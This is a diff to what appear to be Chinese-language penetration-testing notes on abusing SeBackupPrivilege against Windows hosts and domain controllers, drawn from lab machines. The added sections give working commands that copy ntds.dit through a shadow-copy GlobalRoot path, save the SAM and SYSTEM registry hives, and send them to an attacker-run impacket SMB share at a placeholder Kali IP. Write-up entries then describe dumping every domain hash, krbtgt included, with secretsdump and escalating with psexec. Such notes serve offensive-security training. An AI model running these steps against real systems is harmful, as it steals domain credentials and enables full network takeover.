@@ -131,6 +131,21 @@ whoami /priv
 
 ---
 
+*   **方法三：直接透過 GlobalRoot 裝置路徑複製（免手動掛載新磁碟機）**：
+    使用 `vshadow` 建立快照後，可直接從快照裝置名稱（`Shadow copy device name`）複製鎖定的資料庫，無需額外掛載磁碟代號：
+    ```powershell
+    # 1. 建立快照並取得裝置路徑 (例如 \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy2)
+    vshadow.exe -nw -p C:
+
+    # 2. 直接自快照路徑複製 ntds.dit
+    copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy2\windows\ntds\ntds.dit C:\Users\Public\ntds.dit.bak
+
+    # 3. 匯出 SYSTEM 註冊表以取得金鑰
+    reg save hklm\system C:\Users\Public\system.bak
+    ```
+
+---
+
 ### 5. 利用 Robocopy 備份模式複製檔案
 使用 `robocopy` 的 `/B` (Backup mode) 參數，繞過安全存取控制限制，從掛載的快照磁碟機中複製出鎖定的資料庫與解密用的 `SYSTEM` 登錄檔：
 ```powershell
@@ -149,7 +164,24 @@ impacket-secretsdump -ntds ntds.dit -system SYSTEM LOCAL
 
 ---
 
+### 7. 透過 SMB 共享掛載提取備份檔案
+在受限終端環境中，可藉由掛載遠端攻擊機之 SMB 伺服器直接傳回匯出檔案：
+```cmd
+:: 攻擊機端啟動 SMB 伺服器
+impacket-smbserver -smb2support -username kali -password kali share .
+
+:: 目標機端掛載磁碟機並複製 hive 備份檔
+net use x: \\<KALI_IP>\share /user:kali kali
+copy C:\Users\Public\sam.hive x:\
+copy C:\Users\Public\system.hive x:\
+```
+
+---
+
 # 實戰關聯
+*   **靶機應用實例**：
+    *   [[Windows Active Directory 橫向移動]]（在網域控制器上利用 `vshadow.exe` 建立快照，直接透過 `\\?\GLOBALROOT\Device\HarddiskVolumeShadowCopyX\` 裝置路徑提取 `ntds.dit` 與 `SYSTEM` 註冊表，並用 `secretsdump` 本地解析出包含 `krbtgt` 與管理員在內的全網域帳戶 Hash）。
+    *   [[../Windows手法/Windows 提權]]（檢視 `enterpriseuser` 使用者發現其隸屬於 `Backup Operators` 本機群組，具備 `SeBackupPrivilege` 特權。透過 `reg save` 匯出 `SAM` 與 `SYSTEM` 註冊表檔案，並掛載 Kali 之 SMB 共享將檔案傳回本地解析，取得本機 `Administrator` 雜湊值後利用 `impacket-psexec` 成功提權至 SYSTEM）。
 *   **靶機應用實例**：
     *   [[Poseidon]]（在透過 WinRM 登入 DC02 後，發現普通帳戶 `jackie` 擁有 `SeBackupPrivilege` 特權。攻擊者使用 `vshadow.exe` 建立快照並掛載至 `X:\`，再以 `robocopy /B` 成功拷貝出 `ntds.dit` 與 `SYSTEM`，回傳 Kali 後使用 `secretsdump` 成功還原出包括 `Administrator` 與 `krbtgt` 在內的全域雜湊值，為跨域信任攻擊提供了必要的金鑰）。
     *   [[Zeus]]（使用 `d.chambers` 憑證登入 `DC01` 域控後，發現其擁有 `SeBackupPrivilege` 權限。使用 `reg save` 將 `SAM` 和 `SYSTEM` 導出以獲取域控本地 Administrator 的 hash 接管控制；同時亦可使用 Windows 內建的 `diskshadow` 執行腳本建立快照掛載並以 `robocopy /B` 提取出 `ntds.dit` 和 `SYSTEM` 轉儲全網域認證憑證）。
